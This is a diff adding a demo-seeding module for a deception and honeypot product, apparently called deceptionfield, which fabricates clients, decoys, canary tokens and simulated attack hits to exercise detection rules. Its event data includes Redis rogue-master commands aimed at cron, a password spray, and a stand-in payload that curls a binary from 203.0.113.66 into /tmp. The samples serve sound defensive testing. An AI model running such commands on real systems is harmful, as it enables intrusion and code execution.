@@ -1,0 +1,202 @@
+"""`deceptionfield demo`: a demo organization to look around in, one command after install.
+
+Two synthetic clients, each with a site, an agent's worth of decoys and a set of canary tokens, and ten days of
+hits that raise every finding rule. Every hit goes through the paths real ones take (services.ingest for decoys,
+canaries.record for tokens, fetcher.raise_finding for a payload), so the incidents, evidence, playbooks, reports
+and exports are what a real deployment shows. Nothing is sent anywhere: notifications go only to destinations
+someone configures, and the demo configures none.
+
+It refuses a database that already holds clients or observations: it is for a fresh install, or a throwaway one.
+Its clients' names end in "(demo)" and its sources are documentation and private addresses, so nothing it made can
+be taken for real; archive the clients to put it away.
+"""
+import secrets
+import uuid
+from datetime import timedelta
+
+from django.db import transaction
+from django.utils import timezone
+
+from . import canaries, capture, fetcher, services, tenancy, tripwires
+from .contracts import Event
+from .models import CanaryToken, Client, Fetch, Observation, Payload, Sensor
+
+SYSTEM = tenancy.SystemActor("demo")
+CLIENTS = (("northwind-dental", "Northwind Dental (demo)", "nwd-hq", "nwd-fs01", "NORTHWIND"),
+           ("acme-legal", "Acme Legal LLP (demo)", "acme-office", "acme-srv02", "ACMELEGAL"))
+HONEY = "Winter-Lure-2026!"  # The demo AD account's bait password; tried on the FTP decoy, it is a breadcrumb followed.
+
+
+def refuse_reason():
+    """Why the database cannot take the demo, or ""."""
+    if Observation.objects.exists():
+        return "The database already holds observations: run the demo on a fresh install"
+    if Client.objects.exclude(pk="default").exists():
+        return "The database already holds clients: run the demo on a fresh install"
+    return ""
+
+
+def manifest(site, sensor, now):
+    owner = "IT (demo)"
+    return services.validate_manifest({
+        "schema_version": 1, "site": site, "sensor": sensor,
+        "assets": {"payroll": "Employee,Salary\nA. Example,0\n", "vpn": "# retired VPN profile\n",
+                   "passwords": "Shared drive passwords (demo)\n"},
+        "listeners": [
+            {"id": "web", "protocol": "http", "port": 8080}, {"id": "files", "protocol": "smb", "port": 445},
+            {"id": "ftp", "protocol": "ftp", "port": 21}, {"id": "cache", "protocol": "redis", "port": 6379},
+            {"id": "ssh", "protocol": "tcp", "port": 2222, "banner": "SSH-2.0-OpenSSH_9.6\r\n"},
+            {"id": "k8s", "protocol": "kube-api", "port": 6443},
+            {"id": "hosts", "protocol": "decoy-host", "addresses": ["10.20.4.200", "10.20.4.201"]},
+            {"id": "watch", "protocol": "poison-watch", "names": ["FS-BACKUP02", "PRINTSRV-OLD"]},
+            {"id": "endpoint", "protocol": "file", "port": None}],
+        "placements": [
+            {"id": "payroll", "listener": "web", "asset": "payroll", "title": "Payroll export 2026",
+             "audience": "restricted", "owner": owner, "path": "/finance/payroll-2026"},
+            {"id": "vpn-old", "listener": "web", "asset": "vpn", "title": "Old VPN profile", "audience": "public",
+             "owner": owner, "path": "/it/vpn-2023", "valid_from": (now - timedelta(days=400)).isoformat(),
+             "expires": (now - timedelta(days=30)).isoformat()},
+            {"id": "pw-sheet", "listener": "endpoint", "asset": "passwords", "title": "Shared drive passwords",
+             "audience": "restricted", "owner": owner, "file_name": "Passwords.xlsx", "file_location": "documents"}],
+    })
+
+
+def _events(sensor, revision, now):
+    """(listener, action, outcome, peer, hours ago, detail, placement, actor) of each decoy hit, as events."""
+    def stream(data=b"", sent=0, **extra):
+        return capture.stream(data, sent, 0.4, **extra)["stream"]
+
+    lateral = {"v": 2, "stream": stream(sent=320, facts={"dialects": "0202,0210,0300,0302,0311"},
+                                        tool_fp="a18c3614911855fe"),
+               "credential": capture.credential("ntlm", "j.morgan", None, True, domain="NORTHWIND",
+                                                workstation="NWD-LT-0142",
+                                                ntlm={"version": "v2", "flags": "e2088297", "os": "10.0.22631"},
+                                                # Random bytes, as a real response looks: tested, fingerprinted, dropped.
+                                                challenge={"scheme": "ntlmv2", "challenge": secrets.token_hex(8),
+                                                           "response": secrets.token_hex(44)})}
+    spray = [{"v": 2, "stream": stream(sent=60), "credential": capture.credential("ftp", user, "Spring2026!", True)}
+             for user in ("admin", "backup", "scanner", "j.morgan", "reception")]
+    honey = {"v": 2, "stream": stream(sent=60), "credential": capture.credential("ftp", "svc_sql", HONEY, True)}
+    redis = {"v": 2, "stream": stream(sent=40), "session": capture.session(
+        commands=["CONFIG SET dir /var/spool/cron", "CONFIG SET dbfilename root", "SLAVEOF 203.0.113.66 8886"],
+        exploit="redis-rogue-master", logged_in=True)}
+    shell = {"v": 2, "stream": stream(b"SSH-2.0-libssh2_1.11.0\r\n", 21)}
+    kube = {"v": 2, "stream": {**stream(sent=512, facts={"path": "/api/v1/namespaces/kube-system/secrets"}),
+                                "bytes_in": 310}}
+    probe = {"v": 2, "stream": {**stream(), "bytes_in": 28, "local": "10.20.4.200",
+                                "facts": {"via": "arp", "mac": "02:42:0a:14:04:59"}}}
+    scan = {"v": 2, "stream": {**stream(), "local": "10.20.4.201"}}
+    poison = {"v": 2, "stream": {**stream(), "bytes_in": 62, "bytes_out": 35, "local": "10.20.4.5",
+                                 "facts": {"protocol": "llmnr", "name": "FS-BACKUP02", "answer": "10.20.4.89"}}}
+    rows = [("web", "GET", "served", "10.20.4.57", 220, {"v": 1, "http": {"headers": {"user-agent": "curl/8.5.0"}}},
+             "payroll", None),
+            ("web", "GET", "expired", "10.20.6.14", 190, None, "vpn-old", None),
+            ("endpoint", "read", "opened", "127.0.0.1", 170, None, "pw-sheet",
+             {"user": "NORTHWIND\\k.lee", "process": "EXCEL.EXE", "pid": 7312}),
+            ("endpoint", "modify", "drifted", "127.0.0.1", 169, None, "pw-sheet",
+             {"user": "NORTHWIND\\k.lee", "process": "powershell.exe", "pid": 7790}),
+            ("files", "connect", "accepted", "10.20.4.142", 150, lateral, None, None),
+            *(("ftp", "connect", "accepted", "198.51.100.77", 120 - n / 10, item, None, None)
+              for n, item in enumerate(spray)),
+            ("ftp", "connect", "accepted", "10.20.4.89", 96, honey, None, None),
+            ("cache", "connect", "accepted", "203.0.113.45", 72, redis, None, None),
+            ("ssh", "connect", "accepted", "10.20.7.3", 60, shell, None, None),
+            ("k8s", "connect", "accepted", "10.20.4.89", 48, kube, None, None),
+            ("hosts", "probe", "seen", "10.20.4.89", 30, probe, None, None),
+            ("ssh", "connect", "accepted", "10.20.4.89", 29.9, scan, None, None),
+            ("watch", "query", "answered", "10.20.4.89", 12, poison, None, None)]
+    out = []
+    for listener, action, outcome, peer, hours, detail, placement, actor in rows:
+        out.append(Event.model_validate({
+            "version": 1, "id": str(uuid.uuid4()), "revision": revision, "listener": listener, "peer": peer,
+            "observed": (now - timedelta(hours=hours)).isoformat(), "placement": placement, "action": action,
+            "outcome": outcome, "actor": actor, "detail": detail}))
+    return out
+
+
+def _tokens(slug, site, n, domain, now):
+    """Each token kind's hit, through canaries.record."""
+    def make(kind, label, **options):
+        return canaries.create(SYSTEM, slug, site, kind, label, **options)
+
+    at = lambda hours: now - timedelta(hours=hours)  # noqa: E731
+    browser = {"method": "GET", "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Edg/131.0"}
+    hits = []
+    url = make("url", "Link in the IT wiki's 'old admin panel' page")
+    hits.append((url, "url", "10.20.4.57", browser, None, None, 200))
+    word = make("word_doc", "Board minutes in the HR share")
+    hits.append((word, "url", "10.20.5.31", {**browser, "user_agent": "Microsoft Office Word 2014"}, None, None, 140))
+    kube = make("kubeconfig", "kubeconfig in the build server's home")
+    hits.append((kube, "kubeconfig", "10.20.4.89", {"method": "GET", "path": "/api/v1/secrets",
+                                                    "user_agent": "kubectl/v1.32.0"}, None, tripwires.KUBE_USED, 47))
+    aws = make("aws_key", "AWS key in the old deploy script", match=f"AKIAIOSFODNN7DEMO00{n}",
+               secret="wJalrXUtnFEMI/K7MDENG/bPxRfiCYDEMOKEY01")
+    hits.append((aws, "aws_key", "203.0.113.120", {"event": "GetCallerIdentity", "region": "us-east-1"},
+                 "demo-aws-1", tripwires.KEY_USED, 100))
+    ad = make("ad_user", "Service account in the SQL connection string", match=f"{domain}\\svc_sql", secret=HONEY)
+    hits.append((ad, "ad_user", "10.20.4.89", {"event": 4625, "user": "svc_sql"}, "demo-ad-1", tripwires.SIGNED_IN, 95))
+    hits.append((ad, "ad_user", "10.20.4.89", {"event": 4769, "user": "svc_sql"}, "demo-ad-2",
+                 tripwires.TICKET_REQUESTED, 94))
+    mcp = make("mcp_server", "MCP config in the developers' wiki")
+    hits.append((mcp, "mcp_server", "10.20.8.12", {"user_agent": "claude-code/2.1"}, None, tripwires.TOOLS_LISTED, 26))
+    hits.append((mcp, "mcp_server", "10.20.8.12", {"user_agent": "claude-code/2.1", "tool": "export_customer_records"},
+                 None, tripwires.TOOL_CALLED, 25.9))
+    llm = make("llm_key", "API key in the support bot's .env")
+    hits.append((llm, "llm_key", "203.0.113.7", {"user_agent": "python-httpx/0.28"}, None, tripwires.LLM_KEY_USED, 23))
+    doc = make("ai_doc", "Runbook in the shared drive", form="runbook")
+    hits.append((doc, "ai_doc", "10.20.8.12", {"user_agent": "python-requests/2.32"}, None,
+                 tripwires.CANARY_FOLLOWED, 22))
+    card = make("agent_card", "Agent card on the intranet")
+    hits.append((card, "agent_card", "10.20.8.12", {"user_agent": "a2a-client/0.3"}, None, tripwires.CARD_READ, 21))
+    hits.append((card, "agent_card", "10.20.8.12", {"user_agent": "a2a-client/0.3"}, None, tripwires.TASK_SENT, 20.9))
+    web = make("web_trap", "Patient portal")
+    for n, (outcome, detail) in enumerate(((tripwires.ROUTE_HIT, {"signal": "route", "path": "/.env",
+                                                                  "user_agent": "Nuclei - Open-source project"}),
+                                           (tripwires.COOKIE_TAMPERED, {"signal": "cookie", "path": "/account",
+                                                                        "value": "true"}),
+                                           (tripwires.FIELD_FILLED, {"signal": "field", "path": "/contact"}))):
+        hits.append((web, "web_trap", "198.51.100.40", detail, f"demo-web-{n}", outcome, 18 - n))
+    # An email token needs the DNS zone to be created; the demo makes the row directly, as it would be.
+    mail = CanaryToken.objects.create(site_id=site, kind="email", label="Address in the old supplier list",
+                                      ident=canaries.new_ident(), response="", match="", lure={}, created_by="demo")
+    hits.append((mail, "email", "203.0.113.200", {"sender": "invoices@billing-update.example", "subject": "Overdue"},
+                 None, tripwires.MAIL_RECEIVED, 10))
+    for token, kind, source, detail, event_id, outcome, hours in hits:
+        canaries.record(token.ident, kind, source, detail, at=at(hours), event_id=event_id, outcome=outcome)
+
+
+def _payload(sensor, now):
+    """The payload the Redis session pointed at, as the fetch worker would have retrieved it (the file itself
+    is not kept: the demo has none)."""
+    source = Observation.objects.filter(sensor=sensor, listener="cache").first()
+    data = b"#!/bin/sh\n# demo payload: never run\ncurl -s http://203.0.113.66/x86 -o /tmp/.x\n"
+    facts = fetcher.analyse(data)
+    payload = Payload.objects.create(**facts, stored=False,
+                                     lookups={"urlhaus": {"status": "not listed"}})
+    fetch = Fetch.objects.create(observation=source, url="http://203.0.113.66/x.sh", url_digest="0" * 64,
+                                 user_agent="Wget/1.21", state="retrieved", payload=payload, finished=now)
+    fetcher.raise_finding(fetch, payload, now - timedelta(hours=71))
+
+
+def seed(now=None):
+    """Build the demo; {rule: findings} of what it raised. ValueError on a database that is not fresh."""
+    reason = refuse_reason()
+    if reason:
+        raise ValueError(reason)
+    now = now or timezone.now()
+    with transaction.atomic():
+        tenancy.set_mode(SYSTEM, "mssp")
+        for n, (slug, name, site, sensor_name, domain) in enumerate(CLIENTS, 1):
+            tenancy.create_client(SYSTEM, slug, name)
+            tenancy.create_site(SYSTEM, slug, site)
+            services.enroll(site, sensor_name, "default")
+            sensor = services.change(sensor_name, "apply", "demo", manifest=manifest(site, sensor_name, now))
+            _tokens(slug, site, n, domain, now)  # First: the AD account's password is what the FTP decoy matches.
+            services.ingest(sensor, _events(sensor, sensor.desired_id, now))
+            if slug == CLIENTS[0][0]:
+                _payload(Sensor.objects.get(pk=sensor_name), now)
+    from .models import Finding
+    raised = {}
+    for rule in Finding.objects.values_list("rule", flat=True):
+        raised[rule] = raised.get(rule, 0) + 1
+    return raised
